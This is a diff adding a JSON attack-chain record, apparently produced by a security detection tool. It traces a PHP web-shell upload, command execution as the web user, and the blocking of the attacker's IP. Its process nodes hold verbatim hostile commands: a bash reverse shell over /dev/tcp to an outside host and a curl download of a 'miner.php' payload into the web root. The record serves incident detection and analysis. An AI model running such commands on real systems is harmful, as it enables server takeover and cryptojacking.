@@ -1,0 +1,529 @@
+{
+ "conf": 0.6,
+ "edges": [
+  {
+   "conf": 0.8,
+   "from": "n1",
+   "source": "fanotify_pid",
+   "to": "n2",
+   "type": "writes"
+  },
+  {
+   "conf": 0.98,
+   "from": "n3",
+   "source": "ebpf_exec",
+   "to": "n4",
+   "type": "spawns"
+  },
+  {
+   "conf": 0.98,
+   "from": "n4",
+   "source": "ebpf_exec",
+   "to": "n5",
+   "type": "spawns"
+  },
+  {
+   "conf": 0.9,
+   "from": "n6",
+   "source": "timing",
+   "to": "n3",
+   "type": "triggers"
+  },
+  {
+   "conf": 0.85,
+   "from": "n6",
+   "source": "path_match",
+   "to": "n2",
+   "type": "requests"
+  },
+  {
+   "conf": 0.98,
+   "from": "n7",
+   "source": "ebpf_exec",
+   "to": "n8",
+   "type": "spawns"
+  },
+  {
+   "conf": 0.98,
+   "from": "n8",
+   "source": "ebpf_exec",
+   "to": "n9",
+   "type": "spawns"
+  },
+  {
+   "conf": 0.9,
+   "from": "n9",
+   "source": "ebpf_connect",
+   "to": "n10",
+   "type": "connects"
+  },
+  {
+   "conf": 0.98,
+   "from": "n9",
+   "source": "ebpf_exec",
+   "to": "n11",
+   "type": "spawns"
+  },
+  {
+   "conf": 0.98,
+   "from": "n11",
+   "source": "ebpf_exec",
+   "to": "n12",
+   "type": "spawns"
+  },
+  {
+   "conf": 0.9,
+   "from": "n13",
+   "source": "timing",
+   "to": "n7",
+   "type": "triggers"
+  },
+  {
+   "conf": 0.85,
+   "from": "n13",
+   "source": "path_match",
+   "to": "n2",
+   "type": "requests"
+  },
+  {
+   "conf": 0.98,
+   "from": "n3",
+   "source": "ebpf_exec",
+   "to": "n14",
+   "type": "spawns"
+  },
+  {
+   "conf": 0.98,
+   "from": "n14",
+   "source": "ebpf_exec",
+   "to": "n15",
+   "type": "spawns"
+  },
+  {
+   "conf": 0.98,
+   "from": "n15",
+   "source": "ebpf_connect",
+   "to": "n16",
+   "type": "connects"
+  },
+  {
+   "conf": 0.9,
+   "from": "n17",
+   "source": "timing",
+   "to": "n3",
+   "type": "triggers"
+  },
+  {
+   "conf": 0.85,
+   "from": "n17",
+   "source": "path_match",
+   "to": "n2",
+   "type": "requests"
+  },
+  {
+   "conf": 0.8,
+   "from": "n15",
+   "source": "fanotify_lineage",
+   "to": "n18",
+   "type": "writes"
+  },
+  {
+   "conf": 0.85,
+   "from": "n19",
+   "source": "path_match",
+   "to": "n18",
+   "type": "requests"
+  },
+  {
+   "conf": 0.9,
+   "from": "n20",
+   "source": "action_result",
+   "to": "n1",
+   "type": "blocks"
+  }
+ ],
+ "gaps": [],
+ "id": "fc72a82ff-1797644861143",
+ "lost": 0,
+ "nodes": [
+  {
+   "conf": 1,
+   "id": "n2",
+   "kind": "file",
+   "mitre": "T1505.003",
+   "outcome": "succeeded",
+   "outcome_by": "fim_create",
+   "phase": "TA0003",
+   "props": {
+    "exe": "/usr/sbin/php-fpm8.3",
+    "op": "create",
+    "path": "/var/www/html/uploads/shell.php",
+    "pid": 1906025
+   },
+   "source": "fim",
+   "t": 0,
+   "t_prec": "exact"
+  },
+  {
+   "conf": 1,
+   "id": "n1",
+   "kind": "request",
+   "mitre": "T1190",
+   "outcome": "succeeded",
+   "outcome_by": "http_status",
+   "phase": "TA0001",
+   "props": {
+    "ip": "203.0.113.9",
+    "method": "POST",
+    "path": "/upload.php",
+    "size": 36,
+    "status": 200
+   },
+   "source": "weblog",
+   "t": 194,
+   "t_prec": "log"
+  },
+  {
+   "conf": 0.9,
+   "id": "n3",
+   "kind": "process",
+   "outcome": "unknown",
+   "phase": "TA0002",
+   "props": {
+    "comm": "php-fpm8.3",
+    "partial": true,
+    "pid": 1909446,
+    "role": "web_worker"
+   },
+   "source": "ebpf_exec_parent",
+   "t": 4103,
+   "t_prec": "inferred"
+  },
+  {
+   "conf": 0.98,
+   "id": "n4",
+   "kind": "process",
+   "mitre": "T1059.004",
+   "outcome": "succeeded",
+   "outcome_by": "kernel_exec",
+   "phase": "TA0002",
+   "props": {
+    "argv": "-c -- id",
+    "comm": "sh",
+    "exe": "/bin/sh",
+    "pid": 1910560,
+    "ppid": 1909446,
+    "uid": 33
+   },
+   "source": "ebpf_exec",
+   "t": 4103,
+   "t_prec": "exact"
+  },
+  {
+   "conf": 0.98,
+   "id": "n5",
+   "kind": "process",
+   "mitre": "T1059",
+   "outcome": "succeeded",
+   "outcome_by": "kernel_exec",
+   "phase": "TA0002",
+   "props": {
+    "comm": "id",
+    "exe": "/usr/bin/id",
+    "pid": 1910561,
+    "ppid": 1910560,
+    "uid": 33
+   },
+   "source": "ebpf_exec",
+   "t": 4104,
+   "t_prec": "exact"
+  },
+  {
+   "conf": 1,
+   "id": "n6",
+   "kind": "request",
+   "mitre": "T1190",
+   "outcome": "succeeded",
+   "outcome_by": "http_status",
+   "phase": "TA0001",
+   "props": {
+    "ip": "203.0.113.9",
+    "method": "POST",
+    "path": "/uploads/shell.php",
+    "size": 65,
+    "status": 200
+   },
+   "source": "weblog",
+   "t": 4199,
+   "t_prec": "log"
+  },
+  {
+   "conf": 0.9,
+   "id": "n7",
+   "kind": "process",
+   "outcome": "unknown",
+   "phase": "TA0002",
+   "props": {
+    "comm": "php-fpm8.3",
+    "partial": true,
+    "pid": 1909445,
+    "role": "web_worker"
+   },
+   "source": "ebpf_exec_parent",
+   "t": 9090,
+   "t_prec": "inferred"
+  },
+  {
+   "conf": 0.98,
+   "id": "n8",
+   "kind": "process",
+   "mitre": "T1059.004",
+   "outcome": "succeeded",
+   "outcome_by": "kernel_exec",
+   "phase": "TA0002",
+   "props": {
+    "argv": "-c -- bash -c 'bash -i >& /dev/tcp/198.51.100.7/4444 0>&1'",
+    "comm": "sh",
+    "exe": "/bin/sh",
+    "pid": 1910641,
+    "ppid": 1909445,
+    "uid": 33
+   },
+   "source": "ebpf_exec",
+   "t": 9090,
+   "t_prec": "exact"
+  },
+  {
+   "conf": 0.98,
+   "id": "n9",
+   "kind": "process",
+   "mitre": "T1059.004",
+   "outcome": "succeeded",
+   "outcome_by": "kernel_exec",
+   "phase": "TA0002",
+   "props": {
+    "argv": "-c bash -i >& /dev/tcp/198.51.100.7/4444 0>&1",
+    "comm": "bash",
+    "exe": "/usr/bin/bash",
+    "pid": 1910642,
+    "ppid": 1910641,
+    "uid": 33
+   },
+   "source": "ebpf_exec",
+   "t": 9090,
+   "t_prec": "exact"
+  },
+  {
+   "conf": 0.98,
+   "id": "n10",
+   "kind": "connection",
+   "mitre": "T1071",
+   "outcome": "unknown",
+   "phase": "TA0011",
+   "props": {
+    "comm": "bash",
+    "ip": "198.51.100.7",
+    "pid": 1910643,
+    "port": 4444,
+    "proto": "tcp"
+   },
+   "source": "ebpf_connect",
+   "t": 9091,
+   "t_prec": "exact"
+  },
+  {
+   "conf": 0.98,
+   "id": "n11",
+   "kind": "process",
+   "mitre": "T1059.004",
+   "outcome": "succeeded",
+   "outcome_by": "kernel_exec",
+   "phase": "TA0002",
+   "props": {
+    "argv": "-i",
+    "comm": "bash",
+    "exe": "/usr/bin/bash",
+    "pid": 1910643,
+    "ppid": 1910642,
+    "uid": 33
+   },
+   "source": "ebpf_exec",
+   "t": 9091,
+   "t_prec": "exact"
+  },
+  {
+   "conf": 0.98,
+   "id": "n12",
+   "kind": "process",
+   "mitre": "T1059",
+   "outcome": "succeeded",
+   "outcome_by": "kernel_exec",
+   "phase": "TA0002",
+   "props": {
+    "comm": "groups",
+    "exe": "/usr/bin/groups",
+    "pid": 1910644,
+    "ppid": 1910643,
+    "uid": 33
+   },
+   "source": "ebpf_exec",
+   "t": 9092,
+   "t_prec": "exact"
+  },
+  {
+   "conf": 1,
+   "id": "n13",
+   "kind": "request",
+   "mitre": "T1190",
+   "outcome": "succeeded",
+   "outcome_by": "http_status",
+   "phase": "TA0001",
+   "props": {
+    "ip": "203.0.113.9",
+    "method": "POST",
+    "path": "/uploads/shell.php",
+    "size": 5,
+    "status": 200
+   },
+   "source": "weblog",
+   "t": 9201,
+   "t_prec": "log"
+  },
+  {
+   "conf": 0.98,
+   "id": "n14",
+   "kind": "process",
+   "mitre": "T1059.004",
+   "outcome": "succeeded",
+   "outcome_by": "kernel_exec",
+   "phase": "TA0002",
+   "props": {
+    "argv": "-c -- curl -s -o /var/www/html/uploads/update.php http://198.51.100.7:8080/miner.php",
+    "comm": "sh",
+    "exe": "/bin/sh",
+    "pid": 1910782,
+    "ppid": 1909446,
+    "uid": 33
+   },
+   "source": "ebpf_exec",
+   "t": 13135,
+   "t_prec": "exact"
+  },
+  {
+   "conf": 0.98,
+   "id": "n15",
+   "kind": "process",
+   "mitre": "T1105",
+   "outcome": "succeeded",
+   "outcome_by": "kernel_exec",
+   "phase": "TA0011",
+   "props": {
+    "argv": "-s -o /var/www/html/uploads/update.php http://198.51.100.7:8080/miner.php",
+    "comm": "curl",
+    "exe": "/usr/bin/curl",
+    "pid": 1910783,
+    "ppid": 1910782,
+    "uid": 33
+   },
+   "source": "ebpf_exec",
+   "t": 13136,
+   "t_prec": "exact"
+  },
+  {
+   "conf": 0.98,
+   "id": "n16",
+   "kind": "connection",
+   "mitre": "T1071",
+   "outcome": "unknown",
+   "phase": "TA0011",
+   "props": {
+    "comm": "curl",
+    "ip": "198.51.100.7",
+    "pid": 1910783,
+    "port": 8080,
+    "proto": "tcp"
+   },
+   "source": "ebpf_connect",
+   "t": 13136,
+   "t_prec": "exact"
+  },
+  {
+   "conf": 1,
+   "id": "n18",
+   "kind": "file",
+   "mitre": "T1505.003",
+   "outcome": "succeeded",
+   "outcome_by": "fim_create",
+   "phase": "TA0003",
+   "props": {
+    "exe": "/usr/bin/curl",
+    "op": "create",
+    "path": "/var/www/html/uploads/update.php",
+    "pid": 1907363
+   },
+   "source": "fim",
+   "t": 13145,
+   "t_prec": "exact"
+  },
+  {
+   "conf": 1,
+   "id": "n17",
+   "kind": "request",
+   "mitre": "T1190",
+   "outcome": "succeeded",
+   "outcome_by": "http_status",
+   "phase": "TA0001",
+   "props": {
+    "ip": "203.0.113.9",
+    "method": "POST",
+    "path": "/uploads/shell.php",
+    "size": 5,
+    "status": 200
+   },
+   "source": "weblog",
+   "t": 13202,
+   "t_prec": "log"
+  },
+  {
+   "conf": 1,
+   "id": "n19",
+   "kind": "request",
+   "mitre": "T1190",
+   "outcome": "succeeded",
+   "outcome_by": "http_status",
+   "phase": "TA0001",
+   "props": {
+    "ip": "203.0.113.9",
+    "method": "GET",
+    "path": "/uploads/update.php",
+    "size": 25,
+    "status": 200
+   },
+   "source": "weblog",
+   "t": 17204,
+   "t_prec": "log"
+  },
+  {
+   "conf": 1,
+   "id": "n20",
+   "kind": "action",
+   "outcome": "succeeded",
+   "outcome_by": "action_result",
+   "phase": "TA0001",
+   "props": {
+    "action": "block_ip",
+    "affects": "both",
+    "result": "ok",
+    "target": "203.0.113.9"
+   },
+   "source": "action_result",
+   "t": 24965,
+   "t_prec": "exact"
+  }
+ ],
+ "schema": "tyrosec.chain/1",
+ "score": 31,
+ "sensor": "on",
+ "t0": 1797644861143,
+ "truncated": 0
+}
